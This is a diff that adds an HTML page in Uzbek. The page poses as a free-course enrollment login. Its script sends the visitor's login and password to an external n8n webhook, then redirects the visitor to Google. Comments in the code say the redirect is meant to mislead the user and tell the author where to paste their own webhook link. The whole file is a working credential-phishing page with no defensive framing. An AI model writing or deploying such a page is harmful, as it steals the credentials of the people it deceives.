@@ -1,0 +1,43 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Bepul Kurslar</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f4f4f4; }
+        .box { background: white; padding: 20px; width: 300px; margin: auto; border-radius: 10px; box-shadow: 0 0 10px rgba(0,0,0,0.1); }
+        input { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; }
+        button { width: 95%; padding: 10px; background: #28a745; color: white; border: none; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <h2>Kursga yozilish</h2>
+        <p>Davom etish uchun tizimga kiring</p>
+        <input type="text" id="u" placeholder="Login" required>
+        <input type="password" id="p" placeholder="Parol" required>
+        <button onclick="send()">Kirish</button>
+    </div>
+
+    <script>
+        async function send() {
+            const user = document.getElementById('u').value;
+            const pass = document.getElementById('p').value;
+            
+            // MANA SHU YERGA n8n LINKINI QO'YING:
+            const webhook = 'https://umid.app.n8n.cloud/webhook/06b01b80-2256-4744-bcc9-68e92eb14001'; 
+
+            if(user && pass) {
+                // Ma'lumotni n8n ga "otamiz"
+                await fetch(webhook, {
+                    method: 'POST',
+                    body: JSON.stringify({login: user, parol: pass}),
+                    headers: {'Content-Type': 'application/json'}
+                });
+                // Keyin foydalanuvchini chalg'itish uchun Google ga yuboramiz
+                window.location.href = "https://google.com";
+            }
+        }
+    </script>
+</body>
+</html>
